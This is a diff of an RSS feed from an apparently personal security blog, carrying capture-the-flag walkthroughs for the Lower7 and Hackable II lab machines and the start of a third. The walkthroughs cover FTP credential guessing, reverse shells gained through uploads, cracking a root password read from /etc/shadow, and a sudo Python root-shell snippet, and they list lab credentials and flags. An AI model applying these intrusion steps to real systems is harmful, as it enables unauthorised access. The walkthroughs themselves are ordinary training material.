-&lt;li&gt;&lt;strong&gt;Difficulty&lt;/strong&gt;: &lt;code&gt;Low&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS&lt;/strong&gt;: &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.11&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, obtain initial access through FTP and a Node.js file upload, and escalate privileges to root using the shadow group.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;p&gt;I started with RustScan to identify the exposed ports and running services.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.11 -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp   open  ftp     syn-ack vsftpd 2.0.8 or later
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3000/tcp open  http    syn-ack Node.js (Express middleware)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Site doesn&amp;#39;t have a title (text/html; charset=utf-8).
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Supported Methods: GET HEAD POST OPTIONS
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the VulNyx Lower7 machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform</strong>: <code>VulNyx</code></li>
+<li><strong>Difficulty</strong>: <code>Low</code></li>
+<li><strong>OS</strong>: <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.11</code></li>
+</ul>
+<p>The objective was to enumerate the target, obtain initial access through FTP and a Node.js file upload, and escalate privileges to root using the shadow group.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<p>I started with RustScan to identify the exposed ports and running services.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.11 -b <span style="color:#ae81ff">500</span> -- -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>21/tcp   open  ftp     syn-ack vsftpd 2.0.8 or later
+</span></span><span style="display:flex;"><span>3000/tcp open  http    syn-ack Node.js (Express middleware)
+</span></span><span style="display:flex;"><span>|_http-title: Site doesn&#39;t have a title (text/html; charset=utf-8).
+</span></span><span style="display:flex;"><span>| http-methods:
+</span></span><span style="display:flex;"><span>|_  Supported Methods: GET HEAD POST OPTIONS
+</span></span></code></pre></div><p>Only two services were exposed:</p>
+<ul>
+<li><strong>21/tcp:</strong> FTP (vsftpd).</li>
+<li><strong>3000/tcp:</strong> HTTP (Node.js / Express).</li>
+</ul>
+<p>FTP looked interesting, so I decided to investigate it first.</p>
+<hr>
+<h2 id="ftp-enumeration">FTP Enumeration</h2>
+<h3 id="anonymous-ftp-access">Anonymous FTP Access</h3>
+<p>I tried connecting to the FTP service using anonymous authentication.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ftp anonymous@10.10.10.11
+</span></span></code></pre></div><p>The server returned an interesting message containing a username:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>a.clark
+</span></span></code></pre></div><p><img alt="FTP anonymous message" loading="lazy" src="/images/vulnyx/lower7/ftp_message.png"></p>
+<h3 id="discovering-ftp-credentials">Discovering FTP Credentials</h3>
+<p>Since I had discovered a valid username, I investigated whether I could recover its password using a password wordlist.</p>
+<p>The attempt was successful, and I obtained valid FTP credentials for <code>a.clark</code>.</p>
+<p><img alt="Hydra FTP credentials" loading="lazy" src="/images/vulnyx/lower7/hydra_clark.png"></p>
+<p>I successfully authenticated to FTP as <code>a.clark</code>.</p>
+<p><img alt="FTP login as a.clark" loading="lazy" src="/images/vulnyx/lower7/ftp_clark.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="enumerating-the-web-application">Enumerating the Web Application</h3>
+<p>Next, I checked the website running on port 3000.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://10.10.10.11:3000
+</span></span></code></pre></div><p>The website displayed a default page without any particularly useful information.</p>
+<p><img alt="HTTP website" loading="lazy" src="/images/vulnyx/lower7/http.png"></p>
+<h3 id="investigating-file-uploads">Investigating File Uploads</h3>
+<p>Since I already had FTP access as <code>a.clark</code>, I started investigating whether I could upload files that would be accessible through the web application.</p>
+<p>I first tried uploading a simple HTML file.</p>
+<p>However, the web application did not serve the uploaded HTML file as expected.</p>
+<p><img alt="HTML upload attempt" loading="lazy" src="/images/vulnyx/lower7/upload_html.png"></p>
+<p>I then experimented with JavaScript files.</p>
+<p>Interestingly, JavaScript files were accepted and processed by the application, while HTML and PHP files were not.</p>
+<p><img alt="HTML file not accepted" loading="lazy" src="/images/vulnyx/lower7/html_no.png"></p>
+<p>This gave me a new direction.</p>
+<p><img alt="JavaScript work" loading="lazy" src="/images/vulnyx/lower7/js.png"></p>
+<p>By abusing the JavaScript upload functionality, I managed to obtain a reverse shell as <code>a.clark</code>.</p>
+<p><img alt="Reverse shell as a.clark" loading="lazy" src="/images/vulnyx/lower7/rev_shell.png"></p>
+<p>I now had initial access to the machine.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="checking-sudo-and-doas-permissions">Checking Sudo and Doas Permissions</h3>
+<p>After obtaining access as <code>a.clark</code>, I started the usual privilege-escalation enumeration.</p>
+<p>First, I checked for sudo and doas permissions.</p>
+<p><img alt="Checking sudo and doas" loading="lazy" src="/images/vulnyx/lower7/sudo_doas_no.png"></p>
+<p>There were no useful permissions.</p>
+<h3 id="checking-other-users">Checking Other Users</h3>
+<p>Next, I checked the local user accounts.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd | grep sh$
+</span></span></code></pre></div><p><img alt="Checking local users" loading="lazy" src="/images/vulnyx/lower7/no_users.png"></p>
+<p>There were no other interesting user accounts besides <code>a.clark</code>.</p>
+<h3 id="discovering-the-shadow-group">Discovering the Shadow Group</h3>
+<p>While checking the current user&rsquo;s group memberships, I noticed something interesting.</p>
+<p><code>a.clark</code> was a member of the <code>shadow</code> group.</p>
+<p><img alt="Shadow group membership" loading="lazy" src="/images/vulnyx/lower7/shadow_group.png"></p>
+<p>This was particularly interesting because members of this group can potentially read <code>/etc/shadow</code>, depending on the file permissions.</p>
+<p>I checked the file and discovered that the password hashes were accessible.</p>
+<p><img alt="Reading /etc/shadow" loading="lazy" src="/images/vulnyx/lower7/etc_shadow.png"></p>
+<h3 id="cracking-the-root-password">Cracking the Root Password</h3>
+<p>Since I could access <code>/etc/shadow</code>, I extracted the root password hash and prepared it for offline password auditing.</p>
+<p>I used John the Ripper with the RockYou wordlist.</p>
+<p>The attempt successfully recovered the root password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>bassman
+</span></span></code></pre></div><p><img alt="Cracking the root password" loading="lazy" src="/images/vulnyx/lower7/root_crack.png"></p>
+<h3 id="obtaining-root-access">Obtaining Root Access</h3>
+<p>With the recovered password, I switched to the root account.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su root
+</span></span></code></pre></div><p>The authentication was successful!</p>
+<p>I now had root access to the machine.</p>
+<p><img alt="Root access" loading="lazy" src="/images/vulnyx/lower7/root.png"></p>
+<hr>
+<h2 id="attack-path-summary">Attack Path Summary</h2>
+<ol>
+<li>Enumerate the target and discover FTP and HTTP services.</li>
+<li>Connect anonymously to FTP and discover the username <code>a.clark</code>.</li>
+<li>Recover the FTP password.</li>
+<li>Authenticate to FTP as <code>a.clark</code>.</li>
+<li>Investigate the Node.js application and its file upload functionality.</li>
+<li>Discover that JavaScript files are accepted.</li>
+<li>Obtain a reverse shell as <code>a.clark</code>.</li>
+<li>Enumerate sudo permissions, groups, and local users.</li>
+<li>Discover that <code>a.clark</code> belongs to the <code>shadow</code> group.</li>
+<li>Read <code>/etc/shadow</code> and recover the root password offline.</li>
+<li>Switch to root using the recovered password.</li>
+</ol>
+<hr>
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ul>
+<li>Anonymous FTP access can disclose useful information, including usernames.</li>
+<li>Always investigate file upload functionality when interacting with web applications.</li>
+<li>Different file extensions may be handled differently by the application.</li>
+<li>Always check user group memberships during Linux privilege-escalation enumeration.</li>
+<li>Membership in the <code>shadow</code> group can expose sensitive password hashes.</li>
+<li>Weak passwords can make offline password recovery possible.</li>
+<li>Always check whether recovered credentials can be used with <code>su</code>.</li>
+</ul>
+<p>This machine was a good example of how information disclosed through FTP can lead to initial access, while an interesting group membership can provide a path to root.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>a.clark: dragon
+</span></span><span style="display:flex;"><span>root:bassman
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:9f903b45d270a2d0b95c68b4f3aac03f
+</span></span><span style="display:flex;"><span>root:97b79229372dea359415afef3e350241
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Hackable II - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnhub/hackable2/</link>
       <pubDate>Mon, 27 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnhub/hackable2/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.80.46.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.80.46.210&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, abuse anonymous FTP file uploads to gain initial access through a web-accessible upload directory, and escalate privileges by abusing a misconfigured &lt;code&gt;sudo&lt;/code&gt; rule allowing Python execution as root.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/vulnhub/hackable2/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.80.46.210 -- -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.80.46.210:21
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.80.46.210:22
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.80.46.210:80
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;A full Nmap scan was then performed.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;nmap -sSCV -A -oN nmap/ports 10.80.46.210 -p21,22,80
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp open  ftp     ProFTPD
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ftp-anon: Anonymous FTP login allowed
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_-rw-r--r--   1 0 0 109 Nov 26 2020 CALL.html
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 7.2p2 Ubuntu
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache 2.4.18 (Ubuntu)
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only three services were exposed, making them the primary focus for enumeration.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Hackable II VulnHub machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.80.46.142</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.80.46.210</code></li>
+</ul>
+<p>The objective was to enumerate the target, abuse anonymous FTP file uploads to gain initial access through a web-accessible upload directory, and escalate privileges by abusing a misconfigured <code>sudo</code> rule allowing Python execution as root.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/vulnhub/hackable2/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.80.46.210 -- -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.80.46.210:21
+</span></span><span style="display:flex;"><span>Open 10.80.46.210:22
+</span></span><span style="display:flex;"><span>Open 10.80.46.210:80
+</span></span></code></pre></div><p>A full Nmap scan was then performed.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sSCV -A -oN nmap/ports 10.80.46.210 -p21,22,80
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>21/tcp open  ftp     ProFTPD
+</span></span><span style="display:flex;"><span>| ftp-anon: Anonymous FTP login allowed
+</span></span><span style="display:flex;"><span>|_-rw-r--r--   1 0 0 109 Nov 26 2020 CALL.html
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 7.2p2 Ubuntu
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache 2.4.18 (Ubuntu)
+</span></span></code></pre></div><p>Only three services were exposed, making them the primary focus for enumeration.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="ftp">FTP</h3>
+<p>Anonymous FTP authentication was enabled.</p>
+<p><img alt="FTP Login" loading="lazy" src="/images/vulnhub/hackable2/ftp.png"></p>
+<p>Only a single file named <code>CALL.html</code> was present.</p>
+<p>Inspecting the file did not immediately reveal anything useful.</p>
+<p><img alt="CALL.html" loading="lazy" src="/images/vulnhub/hackable2/cat_ftp.png"></p>
+<p>While testing the FTP service, it was discovered that anonymous users could also upload files.</p>
+<p>At this point, I suspected the uploaded files might be served by the web server.</p>
+<hr>
+<h3 id="http">HTTP</h3>
+<p>Browsing to port <strong>80</strong> showed the default Apache page.</p>
+<p>Viewing the page source revealed a hidden hint encouraging directory brute forcing.</p>
+<p><img alt="HTTP Source" loading="lazy" src="/images/vulnhub/hackable2/http_src.png"></p>
+<hr>
+<h3 id="directory-enumeration">Directory Enumeration</h3>
+<p>To locate hidden directories, I used Feroxbuster.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>feroxbuster <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-u http://10.80.46.210 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-w ~/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-x txt,html,js,php,png,jpg,jpeg,xml,sql
+</span></span></code></pre></div><p>The scan quickly identified a directory exposing uploaded FTP files.</p>
+<p><img alt="Directory Enumeration" loading="lazy" src="/images/vulnhub/hackable2/dir_brute.png"></p>
+<p>The previously uploaded test file (<code>CALL1.html</code>) was accessible through the browser, confirming that files uploaded via FTP were served directly by Apache.</p>
+<p><img alt="FTP WEB" loading="lazy" src="/images/vulnhub/hackable2/it_worked.png"></p>
+<p>This provided an ideal path for uploading a web shell.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>A reverse shell payload was uploaded through FTP and executed from the discovered web directory.</p>
+<p>The payload connected back successfully, resulting in a shell as:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>www-data
+</span></span></code></pre></div><p><img alt="Reverse Shell Upload" loading="lazy" src="/images/vulnhub/hackable2/upload_revshell.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--shrek">www-data → shrek</h3>
+<p>During local enumeration, I discovered a hidden file named:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>.runme.sh
+</span></span></code></pre></div><p><img alt="Found .runme.sh" loading="lazy" src="/images/vulnhub/hackable2/fnd_runme.png"></p>
+<p>Reading the file revealed what appeared to be credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>cf4c2232354952690368f1b3dfdfb24d:onion
+</span></span></code></pre></div><p><img alt="Contents of .runme.sh" loading="lazy" src="/images/vulnhub/hackable2/cat_runme.png"></p>
+<p>Using these credentials allowed me to switch to the <code>shrek</code> user.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>shrek:onion
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su shrek
+</span></span></code></pre></div><p><img alt="Switch to shrek" loading="lazy" src="/images/vulnhub/hackable2/brute_su_shrek.png"></p>
+<hr>
+<h3 id="shrek--root">shrek → root</h3>
+<p>The first step was checking sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The output showed that <code>shrek</code> could execute <strong>Python 3.5</strong> as root without supplying a password.</p>
+<p>This is dangerous because Python can execute arbitrary operating system commands through the <code>os</code> module.</p>
+<p>The following commands were sufficient to obtain a root shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> os
+</span></span><span style="display:flex;"><span>os<span style="color:#f92672">.</span>system(<span style="color:#e6db74">&#34;/bin/bash&#34;</span>)
+</span></span></code></pre></div><p>Executing the payload resulted in a root shell.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/vulnhub/hackable2/su_root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>shrek:onion
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<p>The root flag was successfully retrieved.</p>
+<p><img alt="Root Flag" loading="lazy" src="/images/vulnhub/hackable2/root_flag.png"></p>
+]]></content:encoded>
     </item>
-    
     <item>
       <title>Friendly - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/friendly/</link>
       <pubDate>Thu, 16 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/friendly/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.25&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through an anonymous FTP file upload, and escalate privileges by abusing a misconfigured sudo rule that allowed execution of Vim as root.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/friendly/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.25 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp open  ftp     syn-ack ProFTPD
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ftp-anon: Anonymous FTP login allowed (FTP code 230)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_-rw-r--r--   1 root     root        10725 Feb 23  2023 index.html
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    syn-ack Apache httpd 2.4.54 ((Debian))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: Apache/2.4.54 (Debian)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
